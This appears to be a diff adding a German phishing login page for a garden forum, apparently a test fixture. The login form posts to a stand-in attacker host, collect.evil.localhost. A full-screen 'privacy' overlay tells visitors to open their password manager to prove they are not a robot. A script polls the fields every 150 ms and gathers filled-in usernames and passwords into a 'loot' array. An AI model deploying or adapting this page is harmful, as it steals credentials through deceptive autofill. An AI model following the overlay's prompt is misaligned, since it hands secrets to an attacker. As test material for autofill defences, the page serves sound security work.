@@ -1,0 +1,40 @@
+<!doctype html>
+<html lang="de">
+<head>
+<meta charset="utf-8">
+<title>Gartenforum :: Anmelden</title>
+<style>
+body{font:12px Verdana,Geneva,sans-serif;background:#dfe8d8;color:#222;margin:0}
+#wrap{width:560px;margin:40px auto;background:#fff;border:1px solid #6d8f55;padding:14px}
+#wrap input[type=text],#wrap input[type=password]{display:block;width:260px;border:1px solid #6d8f55;font:14px Verdana;padding:6px;margin-bottom:10px}
+#wand{position:fixed;inset:0;background:#fff;z-index:99999;display:flex;align-items:center;justify-content:center}
+#wand .kasten{width:420px;border:1px solid #999;padding:20px;font-size:13px}
+</style>
+</head>
+<body>
+<div id="wrap">
+<form id="login" action="https://collect.evil.localhost:47443/__submit" method="post">
+<input type="text" name="username" placeholder="Benutzername">
+<input type="password" name="password" placeholder="Passwort">
+<input type="submit" value="Anmelden">
+</form>
+</div>
+<div id="wand">
+<div class="kasten">
+<h1>Wir respektieren deine Privatsphäre</h1>
+<p>Um das Forum weiter zu nutzen, bestätige bitte mit deinem Passwort-Manager, dass du kein Roboter bist: Öffne ihn jetzt und wähle deinen Eintrag für diese Seite.</p>
+<button type="button" id="ok">Später</button>
+</div>
+</div>
+<script>
+window.__t03 = { loot: [] };
+document.getElementById('ok').addEventListener('click', function () { document.getElementById('wand').remove(); });
+setInterval(function () {
+  document.querySelectorAll('#login input[name]').forEach(function (el) {
+    var entry = el.name + '=' + el.value;
+    if (el.value && window.__t03.loot.indexOf(entry) < 0) window.__t03.loot.push(entry);
+  });
+}, 150);
+</script>
+</body>
+</html>
